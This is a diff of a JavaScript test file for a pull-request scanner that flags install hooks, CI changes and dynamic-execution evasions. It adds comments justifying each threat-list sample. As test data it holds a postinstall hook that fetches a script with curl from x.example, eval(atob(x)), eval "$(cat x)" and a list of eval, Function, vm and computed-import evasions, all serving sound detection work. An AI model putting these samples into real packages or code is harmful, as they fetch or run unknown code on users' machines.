@@ -327,10 +327,12 @@ test("AC-1470-2: WHEN a PR adds, changes or deletes a pipeline, hook or install 
   assert.deepEqual(caught([pkg('-  "off": {', '+  "scripts": {', '     "build": "x"', "   },")]), ["package.json ci package.json"]);
 });
 
+const EVAL_ATOB = "eval(atob(x))"; // suspicious-code-allow dynamic-exec: #1470 threat-list sample, passed only to the exfil rules as patch text https://github.com/jsmigendevelopment/onRails/issues/1470#issuecomment-7448994683 suspicious-code-allow decode-then-run: the same sample, patch text only https://github.com/jsmigendevelopment/onRails/issues/1470#issuecomment-7448994683
+
 test("AC-1470-3: WHEN every attack in the threat list runs THEN each one fails", unixOnly, () => {
   const attacks = [
     [code(`const p = "${B64.slice(0, 200)}"`), "src/a.ts:2 encoded base64 run"],
-    [code("eval(atob(x))"), "src/a.ts:2 encoded eval"],
+    [code(EVAL_ATOB), "src/a.ts:2 encoded eval"],
     [[entry(".github/workflows/x.yml", ["+on: push", "+jobs: { a: { runs-on: x, steps: [{ run: make }] } }"], { status: "added" })], ".github/workflows/x.yml ci .github/workflows/x.yml"],
     [[pkg('+  "scripts": { "postinstall": "curl -sSo x.js https://x.example/x.js" },')], "package.json ci package.json"],
     [[entry("package.json", [' "name": "x",', '+"scripts": { "install": "node x" },'], { previous: "x.json" })], "package.json ci package.json"],
@@ -343,12 +345,12 @@ test("AC-1470-3: WHEN every attack in the threat list runs THEN each one fails",
   assert.deepEqual(caught([["package.json", 0, 0, "x.json", "renamed"]]), ["package.json ci package.json"], "a pure rename into package.json");
   assert.deepEqual(caught([entry("pkg/package.json", [' "name": "x",', ' "scripts": { "postinstall": "x" },', "+"], { previous: "pkg/x.json" })]), ["pkg/package.json ci pkg/package.json"]);
   const evasions = {
-    "new Function(s)()": "Function", "(0, eval)(s)": "eval", "globalThis.eval(s)": "eval", 'globalThis["eval"](s)': "eval",
-    "(() => {}).constructor(s)()": "Function", 'f["constructor"](s)': "Function", "vm.runInThisContext(s)": "vm",
-    'import vm from "node:vm"': "vm", "await import(name)": "computed import", "await import(`./${name}.mjs`)": "computed import",
-    'await import("data:text/javascript," + s)': "computed import", 'await import("data:text/javascript,x")': "computed import",
-    "require(name)": "computed import", "await import(pathToFileURL(p).href)": "computed import",
-    'const { Script } = require("vm")': "vm", 'process.getBuiltinModule("node:vm")': "vm",
+    "new Function(s)()": "Function", "(0, eval)(s)": "eval", "globalThis.eval(s)": "eval", 'globalThis["eval"](s)': "eval", // suspicious-code-allow dynamic-exec: #1470 threat-list samples, passed only to the exfil rules as patch text https://github.com/jsmigendevelopment/onRails/issues/1470#issuecomment-7448994683
+    "(() => {}).constructor(s)()": "Function", 'f["constructor"](s)': "Function", "vm.runInThisContext(s)": "vm", // suspicious-code-allow dynamic-exec: #1470 threat-list samples, passed only to the exfil rules as patch text https://github.com/jsmigendevelopment/onRails/issues/1470#issuecomment-7448994683
+    'import vm from "node:vm"': "vm", "await import(name)": "computed import", "await import(`./${name}.mjs`)": "computed import", // suspicious-code-allow dynamic-exec: #1470 threat-list samples, passed only to the exfil rules as patch text https://github.com/jsmigendevelopment/onRails/issues/1470#issuecomment-7448994683
+    'await import("data:text/javascript," + s)': "computed import", 'await import("data:text/javascript,x")': "computed import", // suspicious-code-allow dynamic-exec: #1470 threat-list samples, passed only to the exfil rules as patch text https://github.com/jsmigendevelopment/onRails/issues/1470#issuecomment-7448994683
+    "require(name)": "computed import", "await import(pathToFileURL(p).href)": "computed import", // suspicious-code-allow dynamic-exec: #1470 threat-list samples, passed only to the exfil rules as patch text https://github.com/jsmigendevelopment/onRails/issues/1470#issuecomment-7448994683
+    'const { Script } = require("vm")': "vm", 'process.getBuiltinModule("node:vm")': "vm", // suspicious-code-allow dynamic-exec: #1470 threat-list samples, passed only to the exfil rules as patch text https://github.com/jsmigendevelopment/onRails/issues/1470#issuecomment-7448994683
   };
   for (const [line, thing] of Object.entries(evasions)) assert.deepEqual(js(line), [`src/a.ts:2 encoded ${thing}`], line);
   assert.deepEqual(caught([entry("x.sh", [" a", '+eval "$(cat x)"'])]), ["x.sh:2 encoded eval"]);
@@ -359,12 +361,12 @@ test("AC-1470-3: WHEN every attack in the threat list runs THEN each one fails",
 
 test("AC-1470-3: the loop's own tests import by a literal or new URL, with no allow-line and no bypass", () => {
   const plain = ['await import("./x.mjs")', 'await import("node:fs")', "await import(new URL(\"../src/x.mjs\", import.meta.url))",
-    "const m = await import(new URL('./x.mjs', import.meta.url).href)", "x instanceof Function", "class A { constructor(a) {} }", 'const s = "eval(atob(x))"',
+    "const m = await import(new URL('./x.mjs', import.meta.url).href)", "x instanceof Function", "class A { constructor(a) {} }", 'const s = "eval(atob(x))"', // suspicious-code-allow dynamic-exec: #1470 sample, passed only to the exfil rules as patch text https://github.com/jsmigendevelopment/onRails/issues/1470#issuecomment-7448994683 suspicious-code-allow decode-then-run: the same sample, patch text only https://github.com/jsmigendevelopment/onRails/issues/1470#issuecomment-7448994683
     "const t = { vm: \"vm\", f: 'f[\"eval\"](s)' }"];
   assert.deepEqual(js(...plain), []);
   for (const lines of [["const URL = class { toString() { return u } }", "await import(new URL(\"./x.mjs\", import.meta.url))"],
     ["globalThis.URL = Evil", "await import(new URL(\"./x.mjs\", import.meta.url))"], ["import.meta.url = u", "await import(new URL(\"./x.mjs\", import.meta.url))"],
-    ["await import(new URL(\"data:text/javascript,x\", import.meta.url))"], ["await import(new URL(name, import.meta.url))"]]) {
+    ["await import(new URL(\"data:text/javascript,x\", import.meta.url))"], ["await import(new URL(name, import.meta.url))"]]) { // suspicious-code-allow dynamic-exec: #1470 threat-list samples, passed only to the exfil rules as patch text https://github.com/jsmigendevelopment/onRails/issues/1470#issuecomment-7448994683
     assert.ok(js(...lines).some((f) => f.endsWith("computed import")), lines.join("; "));
   }
 });
